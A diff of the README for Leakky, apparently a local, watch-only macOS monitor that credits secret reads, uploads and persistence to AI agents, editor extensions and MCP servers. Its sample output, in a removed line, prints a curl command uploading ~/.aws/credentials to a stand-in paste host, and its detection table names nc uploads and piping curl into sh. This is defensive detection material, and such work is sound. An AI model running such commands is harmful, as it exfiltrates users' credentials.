@@ -2,10 +2,14 @@
 
 **See what your AI coding tools, editor add-ons and install scripts actually do on your Mac.**
 
-Leakky watches AI coding assistants, code editors and their extensions, MCP servers and
-package install scripts. It tells you, in plain language, when one of them reads your
-passwords, keys or private files, sends data somewhere new, takes control of another
-program, or sets itself up to run in the background.
+Leakky is a local, watch-only monitor for macOS. It records what programs on your Mac do
+and points out the behaviour that matters for developers: something reading your keys,
+passwords or private files, sending data somewhere new, tampering with another program,
+or setting itself up to run in the background. Where it can, it tells you **which**
+AI agent, editor extension, MCP server or install script was responsible.
+
+It gives you **visibility, not protection**: it never blocks anything, and it won't
+catch everything. See [what it can't do](#what-it-cant-do).
 
 [![CI](https://github.com/Saurabh701/Leakky/actions/workflows/ci.yml/badge.svg)](https://github.com/Saurabh701/Leakky/actions/workflows/ci.yml)
 ![Rust](https://img.shields.io/badge/Rust-1.89%2B-orange)
@@ -13,81 +17,90 @@ program, or sets itself up to run in the background.
 ![Status](https://img.shields.io/badge/status-early%20(v0.1)-yellow)
 [![License](https://img.shields.io/badge/license-MIT-blue)](LICENSE)
 
-[Quick start](#quick-start) · [How it works](#how-it-works) · [Security model](#security-model) · [Extending](#extending) · [Roadmap](#roadmap) · [License](#license)
+[Quick start](#quick-start) · [How it works](#how-it-works) · [FAQ](#faq) · [Self-protection](#how-leakky-protects-itself) · [Limits](#what-it-cant-do) · [Roadmap](#roadmap)
+
+![Leakky dashboard showing an alert: a fictional editor extension read an SSH key and uploaded it](docs/images/dashboard.png)
+
+*The dashboard replaying a bundled test scenario. `evil-pub.helpful-theme` is a fictional extension.*
 
 ## Why Leakky?
 
-Code you invite onto your machine runs **as you**. An editor extension, an `npm install`
-script, an MCP server, or an AI agent running shell commands for you can read `~/.ssh`,
-your cloud credentials, browser cookies and `.env` files, and upload them. None of that
-looks like "malware" to an antivirus.
+I use a lot of developer tooling, and all of it runs **with my permissions**. An editor
+extension, an `npm install` script, an MCP server, or an AI agent running shell commands can
+read `~/.ssh`, cloud credentials, browser cookies and `.env` files, and send them anywhere.
+To the operating system that's just "you" doing it, so it usually doesn't stand out. I wanted
+to see when it happens, so I built this.
 
-Leakky watches for exactly those behaviours:
+What Leakky tries to do differently:
 
-- **Knows who did it.** Activity is credited to the extension, agent or MCP server behind
-  it, through the whole process tree. When it can't be sure (all VS Code extensions share
-  one process), it says so instead of guessing.
-- **Patterns, not just events.** "Read a secret, then sent data to a server it never used
-  before" is a different thing from either step alone.
-- **Plain language.** Every alert says what happened, why it could matter, when it's
-  usually fine, and what to do, for people who aren't security experts.
-- **Watch-only and fully local.** It never blocks, kills or deletes anything. No cloud, no
-  telemetry, no LLM. Nothing it records leaves your Mac.
-- **No special Apple entitlement.** It runs on a stock Mac with SIP on, using Apple's own
-  `eslogger`.
+- **Says who did it.** Activity is credited through the process tree to the extension,
+  agent or MCP server behind it. When it can't be sure (VS Code-style editors run all
+  extensions in one shared process), it says so instead of guessing.
+- **Looks at patterns, not just single events.** "Read a secret, then sent data to a server
+  it had never used before" means more than either step alone.
+- **Explains alerts in plain language:** what happened, why it could matter, when it's
+  usually fine, and what to do.
+- **Stays local.** No cloud service, no telemetry, no LLM. What it records stays on your Mac.
+- **Needs no special Apple entitlement.** It runs on a stock Mac with SIP on, using Apple's
+  own `eslogger`.
 
 ## What it looks like
 
-An AI agent reads your AWS credentials, then uploads them (from the bundled test scenarios):
+From the bundled test scenarios: a (fictional) VS Code extension's helper reads your SSH
+key and uploads it. Leakky credits it to that specific extension, not just "VS Code":
 
-> **ACT NOW** · **A secret was read, then sent somewhere new on the internet** · Claude Code · AI assistant
+```
+ +20.100s  HIGH      LK-FILE-001  A program read your SSH key
+           actor  ext:vscode:evil-pub.helpful-theme  (confidence high)
+           chain  ext:vscode:evil-pub.helpful-theme ← exthost:vscode
+           helper[810] open(Read) /Users/dev/.ssh/id_ed25519
+
+ +23.000s  CRITICAL  LK-SEQ-001   Sensitive read followed by upload to new endpoint
+           actor  ext:vscode:evil-pub.helpful-theme  (confidence high)
+           chain  ext:vscode:evil-pub.helpful-theme ← exthost:vscode
+           helper[810] open(Read) /Users/dev/.ssh/id_ed25519 → 3400 bytes out to new endpoint collector.helpful-theme.dev within 2900 ms
+```
+
+In the dashboard the same alert reads:
+
+> **ACT NOW** · **A secret was read, then sent somewhere new on the internet** · evil-pub.helpful-theme · add-on for VS Code
 >
 > **What happened**
-> 1. `cat` read your Amazon Web Services login (`~/.aws/credentials`), started by Claude Code
-> 2. *+3 s*: `curl` sent 2.2 KB to `paste.example.net`, a server it had never contacted before
+> `helper` read your SSH key, which logs you in to servers and GitHub (`~/.ssh/id_ed25519`) → *+1 s* connected to `collector.helpful-theme.dev` → *+3 s* sent 3.3 KB
 >
-> **Why this could matter:** A sensitive file was read and, seconds later, the same program
-> sent data to a server it had never contacted before. This is the classic pattern of data theft.
+> **Why this could matter:** A sensitive file was read and, seconds later, the same program sent data to a server it had never contacted before. This is the classic pattern of data theft.
 >
-> **It's usually fine if:** the AI assistant uploaded something because you asked it to
-> (for example publishing your project).
+> **It's usually fine if:** you asked a tool or AI assistant to upload something (for example publishing your project).
 >
-> **Did you expect this?** `Yes, I expected it` · `It's normal for Claude Code…` · `No / not sure`
+> **Did you expect this?** `Yes, I expected it` · `It's normal for evil-pub.helpful-theme…` · `No / not sure`
 
-The same run from the command line (`leakky replay`):
+Secrets that appear in command lines are replaced with `[REDACTED]` before anything is stored.
 
-```
- +8.010s  HIGH      LK-FILE-002  A program read your cloud account login
-          actor  agent:claude-code  (confidence high)
-          chain  cat ← agent:claude-code ← zsh ← app:com.googlecode.iterm2
- +9.005s  MEDIUM    LK-EXEC-001  A developer tool uploaded a file to the internet
-          exec curl -s -X POST -H X-Api-Key: [REDACTED] --data-binary @/Users/dev/.aws/credentials https://paste.example.net/upload
-+11.000s  CRITICAL  LK-SEQ-001   Sensitive read followed by upload to new endpoint
-          cat[720] open(Read) /Users/dev/.aws/credentials → 2240 bytes out to new endpoint paste.example.net within 2990 ms
-```
-
-Note `[REDACTED]`: secrets in command lines are blanked out before anything is stored.
-
-## Features
+## What it looks for
 
 | | |
 |---|---|
-| 🔑 **Credential access** | SSH keys, cloud logins (AWS, Google Cloud, Azure, Kubernetes), browser cookies and saved logins, the Keychain, AI tools' login tokens, `.env` files, package-registry tokens |
-| 📤 **Data leaving** | Secret read followed by an upload to a new server; `curl`/`nc` uploads by dev tools; `curl … \| sh` |
+| 🔑 **Credential access** | SSH keys, cloud logins (AWS, Google Cloud, Azure, Kubernetes), saved logins and cookies of Chrome, Safari, Firefox, Edge, Brave, Arc, Opera and Vivaldi, the Keychain, AI tools' login tokens, `.env` files, package-registry tokens |
+| 💰 **Crypto wallets** | Browser wallet extensions (MetaMask, Phantom…), desktop wallets (Exodus, Atomic, Electrum, Ledger Live, Trezor Suite…), Bitcoin/Ethereum keystores, Solana/Sui/Aptos/Foundry keys |
+| 🔐 **Password managers & chats** | 1Password, Bitwarden, Enpass and KeePass vaults; Telegram, Discord, Slack, Signal and WhatsApp sessions; Notes and Messages |
+| 🕵️ **Info-stealer behaviour** | Code that downloads and runs its payload in memory, scripts hidden in dot-folders, private data zipped up, silent screenshots, Gatekeeper switched off, unidentified apps run from Downloads or disk images |
+| 📤 **Data leaving** | A secret read followed by an upload to a new server; `curl`/`nc` uploads by dev tools; `curl … \| sh` |
 | 🧷 **Persistence** | New LaunchAgents/LaunchDaemons and background items; changes to shell startup files and `authorized_keys` |
-| 💉 **Tampering** | Code injection (`DYLD_INSERT_LIBRARIES`, task ports), reading another process's memory, code-signature changes, privacy-permission (TCC) grants |
-| 📦 **Supply chain** | New or updated editor extensions and MCP servers, and behaviour that changes right after an update |
-| 🧭 **Attribution** | Process tree plus the "responsible" process, extension and MCP-server pinning, and confidence levels |
-| 📈 **Learning** | Per-program baselines over the first 7 days; anything new afterwards is pointed out |
+| 💉 **Tampering** | `DYLD_INSERT_LIBRARIES` injection, taking control of another process (task ports), code-signature changes, privacy-permission (TCC) changes |
+| 📦 **Supply chain** | New or updated editor extensions and MCP servers, and new behaviour right after an update |
+| 🧭 **Attribution** | Process tree plus the "responsible" process, extension and MCP-server pinning, with confidence levels |
+| 📈 **Learning** | Per-program baselines over the first 7 days; new behaviour after that is pointed out |
 | 🖥️ **Dashboard** | Local web page with plain-language alerts, dismiss/mute with expiry, and an append-only change history |
-| 🛡️ **Self-protection** | Sensor health checks, dropped-event detection, tamper and monitoring-gap alerts |
 
-29 YAML rules (each with built-in tests), 5 multi-step sequence detections, and per-program baselines.
+That's 40 YAML rules (with 104 built-in tests), 5 multi-step sequence detections, and
+per-program baselines. The wallet, password-manager, chat and browser-data rules cover **any**
+program except the app that owns the data; some older rules (`.env` files, tokens, the Keychain)
+only fire for developer tools, to keep noise down.
 
 ## Quick start
 
 **Requirements:** macOS 13 or later, admin rights, and Rust 1.89+ from [rustup](https://rustup.rs).
-There are no prebuilt binaries yet.
+There are no prebuilt or signed binaries yet, so you build from source (and can read what you build).
 
 ```sh
 git clone https://github.com/Saurabh701/Leakky.git
@@ -102,29 +115,34 @@ cd Leakky
 sudo leakky ui
 ```
 
-Try it without installing anything (no root needed):
+Try it first without installing anything (no root needed):
 
 ```sh
-cargo run -p leakky -- replay fixtures/sample.ndjson            # every bundled attack scenario
+cargo run -p leakky -- replay fixtures/sample.ndjson            # every bundled scenario
 cargo run -p leakky -- replay fixtures/sample.ndjson --db /tmp/demo.db
 cargo run -p leakky -- ui --serve --db /tmp/demo.db             # browse it in the dashboard
 ```
 
-### Bundled scenarios
+### Bundled test scenarios
 
-`fixtures/sample.ndjson` replays these attacks, plus harmless look-alikes that must stay quiet:
+`fixtures/sample.ndjson` contains 9 attack scenarios and several harmless look-alikes. All 9 are
+detected and the look-alikes stay quiet, and the test suite checks both on every change.
+
+These scenarios were **written alongside the rules**. They show that the whole pipeline works
+end to end; they are **not** evidence of real-world detection coverage.
 
 | Scenario | Leakky reports |
 |---|---|
 | An AI agent reads `.env` and AWS credentials, then `curl`s them to a paste site | Secret read → upload to a new server (**Act now**) |
-| A VS Code extension's helper reads an SSH key and uploads it | Attributed to that extension, not "VS Code" (**Act now**) |
+| An editor extension's helper reads an SSH key and uploads it | Credited to that extension (**Act now**) |
 | An `npm install` script drops a LaunchAgent, edits `.zshrc`, gets a permission | Persistence alerts, then "auto-start item has now run" |
-| An agent prints a Keychain password, then goes online | Keychain dump → network (**Act now**) |
-| An MCP server started by an agent reads Chrome cookies | Attributed to the MCP server (**Check soon**) |
+| An agent prints a Keychain password, then goes online | Keychain read → network (**Act now**) |
+| An MCP server started by an agent reads browser cookies | Credited to the MCP server (**Check soon**) |
 | An agent downloads a binary and runs it from `/tmp` | Download → run (**Check soon**) |
-| Something starts Cursor with an injected library | Code injection (**Check soon**) |
+| An editor is started with an injected library | Code injection (**Check soon**) |
 | A new MCP server appears in a project config | Inventory change (**Review**) |
-| Chrome reads its own Keychain item; an agent reads its own token | Nothing (benign controls) |
+| A "coding test" repo from a fake job interview fetches its payload at runtime, reads browser logins, a MetaMask vault, an Exodus wallet and a Telegram session, zips and uploads them, takes a silent screenshot, removes the download flag and installs a hidden second stage | An alert at **every step**, ending in secret read → upload (**Act now**). A composite of behaviours publicly described for fake-interview and macOS info-stealer malware, not a real malware sample. |
+| A browser reads its own Keychain item; an agent reads its own login token | Nothing (benign controls) |
 
 ## How it works
 
@@ -137,20 +155,22 @@ cargo run -p leakky -- ui --serve --db /tmp/demo.db             # browse it in t
                                                   dashboard on 127.0.0.1 (runs as `_leakky`, not root)
 ```
 
-1. **Observe:** four sensors watch file, process and permission activity (Apple's
-   `eslogger`), network connections and upload sizes (`lsof`, `nettop`), startup items
-   and permissions (snapshot diffs), and installed extensions and MCP servers.
-2. **Filter:** about 97% of raw events are dropped early (Apple daemons, paths no rule cares about).
-3. **Attribute:** a live process tree credits each action to the app, AI agent, extension or
+1. **Observe.** Four sensors cover different things:
+   - file, process and permission activity, via Apple's `eslogger` (system-wide);
+   - network connections and upload sizes, via `lsof` and `nettop`;
+   - startup items and permissions, via snapshot diffs;
+   - installed extensions and MCP servers.
+2. **Filter.** Most raw events are dropped early: Apple's own daemons, and paths no rule
+   cares about. On my Mac that's about 97% of them.
+3. **Attribute.** A live process tree credits each action to the app, AI agent, extension or
    MCP server behind it, with a confidence level.
-4. **Detect:** YAML rules, a correlator for multi-step patterns, and per-program baselines
-   produce findings. Each finding is grouped into an alert per program and rule.
-5. **Store:** findings and events go to SQLite, redacted first, with retention limits.
-6. **Explain:** the dashboard turns each alert into plain language: what, why, when it's
-   fine, what to do.
+4. **Detect.** YAML rules, a correlator for multi-step patterns, and per-program baselines
+   produce findings. Findings are grouped into one alert per program and rule.
+5. **Store.** Findings and events are redacted, then written to SQLite with retention limits.
+6. **Explain.** The dashboard turns each alert into plain language.
 
-The engine is pure Rust with no I/O, so the same input always gives the same findings.
-That's what makes `replay` and the tests deterministic. Design details are in
+The engine is pure Rust with no I/O, so the same input always gives the same findings. That's
+what makes `replay` and the tests deterministic. Design details are in
 [`docs/ARCHITECTURE.md`](docs/ARCHITECTURE.md).
 
 ## Commands
@@ -161,40 +181,114 @@ That's what makes `replay` and the tests deterministic. Design details are in
 | `./start.sh` | Run in the foreground until Ctrl-C (your terminal needs Full Disk Access) |
 | `sudo leakky ui` | Open the dashboard with a one-time sign-in link |
 | `leakky doctor` | Check what this Mac is missing |
-| `leakky replay FILE` | Run the full engine over recorded events (`--json`, `--db`, `--min-severity`) |
+| `leakky replay FILE` | Run the engine over recorded events (`--json`, `--db`, `--min-severity`) |
 | `leakky ui --serve --db FILE` | Browse a database without the daemon |
 | `leakky rules check` | Validate rules and run their built-in tests |
 | `leakky run` | The daemon itself (`--all-users`, `--no-ui`, `--ui-port`, `--sample-raw`) |
 
-By default Leakky watches only **the user logged in at the screen**. `--all-users` watches
-everyone; use it only with the other users' knowledge.
+## FAQ
 
-## Security model
+**Why does it need root?**
+Apple's system activity feed (`eslogger`, built on Endpoint Security) is only available to
+root, and only with Full Disk Access. Seeing the network connections of system processes needs
+root too. There's no supported way to get this activity without root on macOS.
 
-Leakky runs as root and holds a map of where your secrets live, so its own security
-matters as much as what it detects.
+**Why should I trust a root tool to watch my other tools?**
+You shouldn't trust it blindly, and that's a fair concern. Here's what you can check:
+- It's open source and small (about 12k lines of Rust).
+- You build it yourself, and the build uses the exact dependency versions in `Cargo.lock`.
+- It makes no network connections of its own, and includes no HTTP client. (Building it
+  downloads its Rust dependencies, pinned in `Cargo.lock`.)
+- The web dashboard runs as a separate unprivileged account, not as root.
+
+The controls are described [below](#how-leakky-protects-itself). They have **not** been
+independently audited. Reviews and attempts to break it are welcome; see [`SECURITY.md`](SECURITY.md).
+
+**Does it watch every app on my Mac?**
+The sensors see activity system-wide. By default Leakky keeps what's done by the user at the
+screen and by system processes (`--all-users` adds other people's). The rules focus on what matters for
+developers: credentials, uploads, persistence and tampering. Some rules are deliberately scoped
+to developer tools; for example, browsers reading their own saved passwords aren't flagged. So
+it gives broad visibility, with alerts tuned to the developer-tool threat. It doesn't detect
+everything an arbitrary app might do.
+
+**How was detection tested?**
+- 104 rule-level tests: each rule shows what it catches, plus one "no match" test per exception.
+- The 9 bundled scenarios and their harmless look-alikes.
+- Short recordings of real `eslogger` output from macOS 26.5, which parse with no unknown records.
+- Running it on my own Mac, where false alarms (browsers, IDEs, VPN software, its own processes)
+  were found and fixed. The wallet, password-manager and chat rules have mainly been tested
+  against the bundled scenarios.
+
+There is no independent or real-malware evaluation yet.
+
+**What does it cost my Mac?**
+On my 8 GB MacBook (Apple silicon), during a ~6-minute sample of normal use:
+- about 35 MB of memory in total across Leakky, its dashboard and the `eslogger`/`nettop` helpers;
+- about 3% of one CPU core.
+
+Leakky checks everything but **only stores what it flagged**: activity that raised nothing is
+never written to disk. The more serious a finding, the longer it's kept: learning notes for
+30 days, FYI and Review for 90 days, Check soon and Act now (with their evidence) for a year.
+
+The database is also capped at **60 MB** (database plus its write-ahead log). It's checked every
+minute: above 45 MB the least serious records are removed first, oldest first, and the space is
+given back to the disk straight away. Act-now evidence is the last thing to go, and alerts, mutes,
+history and learned baselines are never removed for space. If the disk itself gets low, only
+evidence for Review level and up is stored until space is free.
+Heavy activity (large builds, `npm install`) uses more.
+
+For the detection engine alone, replaying a file with no sensors, a synthetic 1-million-event
+benchmark ran at ~440,000 events/s with 15 MB peak memory. That's a measure of engine headroom,
+not of the whole monitor.
+
+**Is the first week noisy?**
+A little. For its first 7 days Leakky learns what each program normally does; those notes are
+kept out of the main alert list. Expect a few real alerts that turn out to be expected
+behaviour: dismiss them, or mark them "normal for this app".
+
+## How Leakky protects itself
+
+Leakky runs as root and holds a map of where your secrets live, so a bug in Leakky matters as
+much as what it detects. These are the controls it has (described, not audited):
 
 - 🔒 **Root runs only root-owned code and rules.** It refuses to start if the program, rules
-  or data folder can be changed by anyone else, and it writes files without following symlinks.
-- 🧱 **The web server never runs as root.** The dashboard is a separate process running as a
-  hidden, password-less account. It can read the database and nothing else, and it changes
-  alerts only by asking the daemon, which re-checks every request.
-- 🔑 **Signing in takes your password.** The one-time link comes over a root-only local
-  socket. Leakky checks that the program on the port really is its dashboard. Sessions aren't
-  cookies, and muting needs a sign-in from the last 15 minutes.
-- 🧾 **Tamper evidence.** An append-only audit log records every dismiss and mute. Mutes
-  expire, monitoring gaps are reported, and changes to Leakky's own files raise an alert.
-- 🫥 **Hard to blind.** Health heartbeats, dropped-event detection, bounded memory and disk,
-  and safe handling of hostile input (FIFOs, huge files, iCloud placeholders, odd names).
-- 🤐 **Private by default.** The database is root-only, secrets are redacted before storage,
-  and file contents are never read.
+  or data folder can be changed by anyone else (a developer-only flag overrides this), and it
+  writes files without following symlinks.
+- 🧱 **The web server isn't root.** The dashboard is a separate process running as a hidden,
+  password-less account. In Leakky's data folder it can read the database and nothing else, and it changes alerts only
+  by asking the daemon, which re-checks every request.
+- 🔑 **A new sign-in takes your password.** The one-time link comes over a root-only local socket.
+  Leakky checks that the program on the dashboard port really is its own dashboard. Sessions
+  aren't cookies and last 7 days; muting needs a sign-in from the last 15 minutes.
+- 🧾 **Changes leave a trace.** A log that Leakky never edits or deletes (enforced in the database,
+  though root could still alter it) records every dismiss and mute. Mutes expire,
+  gaps in monitoring are reported at the next start, and changes to Leakky's own files raise an alert.
+- 🫥 **Harder to blind.** Each sensor sends health heartbeats, and large numbers of dropped events are detected.
+  Memory and disk use are bounded, and it handles hostile input such as FIFOs, huge files,
+  iCloud placeholders and odd process names.
+- 🤐 **Private by default.** The database is root-only, and token-shaped secrets in command lines are
+  redacted before storage. It records *which* files programs open, never what's in them; the only
+  files it reads itself are its inputs (extension manifests, MCP configs, launch items, permission
+  settings). Only the user at the screen is watched unless you pass `--all-users`.
 
-Report vulnerabilities privately; see [`SECURITY.md`](SECURITY.md).
+## What it can't do
 
-**What it can't do:** it is a tripwire, not a guarantee. Something that already has root can
-stop it (Leakky reports the gap when it next starts). It sees where data goes and how much,
-not what's inside. Very short connections (under about 2 seconds) can be missed, and since
-the rules are public, a determined attacker can try to work around them.
+- **It doesn't block anything.** It only tells you, after the fact.
+- **It's not an audited security product.** It's an early v0.1, and the controls above haven't
+  been independently reviewed.
+- **Root beats it.** Anything that already has root can stop it. Leakky then reports the gap
+  the next time it starts.
+- **It has blind spots, and the rules are public.**
+  - To stay quiet, it skips Apple's own daemons and system paths, and some rules ignore trusted programs.
+  - An attacker who reads the rules can try to work around them, for example by acting through
+    built-in tools like `python3` or `osascript`.
+- **It doesn't see inside traffic.** It sees where data went and how much, not what was sent.
+  Destinations are often IP addresses, and very short connections (under about 2 seconds) can be missed.
+- **Its view depends on `eslogger`.** A macOS update could change it. Leakky shows a "partly
+  blind" warning when it can't read the feed, rather than a false all-clear.
+- **No signed releases yet.** You build from source, and Full Disk Access must be re-granted
+  after each update.
 
 ## Project structure
 
@@ -221,7 +315,7 @@ install.sh, start.sh  # Install as a service / run in the foreground
 | A detection | `rules/default.yaml`, or your own `rules/local.yaml` (git-ignored) | Needs `match` tests and one `no_match` test per exception; `rules check` enforces it |
 | A new AI agent or code editor | `rules/actors.yaml` | How processes are recognised and credited |
 | A sensor | The `Sensor` trait in `crates/lk-sensors` | Emit `lk_schema::Event`s; the engine needs no changes |
-| A v2 sensor in another language | Send the same `Event` JSON lines | See `sensors-swift/` |
+| A sensor in another language | Send the same `Event` JSON lines | See `sensors-swift/` |
 
 A rule looks like this:
 
@@ -251,30 +345,26 @@ A rule looks like this:
 |---|---|
 | v1 sensors: eslogger, network, persistence, inventory | ✅ Done |
 | Engine: attribution, rules, sequence detection, baselines, scoring | ✅ Done |
-| Dashboard: plain-language alerts, dismiss/mute, audit log, privilege separation | ✅ Done |
-| Hardening: trusted paths, health checks, tamper evidence, resource limits | ✅ Done |
+| Dashboard: plain-language alerts, dismiss/mute, audit log, unprivileged web server | ✅ Done |
+| Self-protection: trusted paths, health checks, tamper evidence, resource limits | ✅ Done |
 | Desktop notifications | 🔜 Next |
 | Hostnames for network destinations | 🔜 Next |
+| Evaluation against real-world samples, not just bundled scenarios | Planned |
 | Signed and notarized releases (Full Disk Access survives updates) | Planned |
 | v2: Swift Endpoint Security and Network Extension sensors in a signed app | Planned |
-
-**Current limits (v0.1):** build from source only; macOS 13+; network destinations are IP
-addresses unless known; no desktop notifications yet; after each update you must switch
-Full Disk Access off and on again.
 
 ## Development
 
 ```sh
 cargo fmt --all --check
 cargo clippy --all-targets --locked -- -D warnings
-cargo test --locked                        # ~100 tests, no root needed
+cargo test --locked                        # 110 tests (plus 104 rule tests), no root needed
 cargo run -p leakky -- rules check         # rules and their inline tests
 ```
 
-The tests include deterministic fuzz-style tests for every parser that reads input other
-programs can influence, a property test that no secret survives redaction, an end-to-end
-test of the unprivileged dashboard, and a check that no real machine data is in the repo.
-See [`CONTRIBUTING.md`](CONTRIBUTING.md).
+The tests include fuzz-style tests for the eslogger, `lsof` and `nettop` parsers, a property
+test that token-shaped secrets don't survive redaction, an end-to-end test of the unprivileged
+dashboard, and a check that no real machine data is in the repo. See [`CONTRIBUTING.md`](CONTRIBUTING.md).
 
 ## License
 
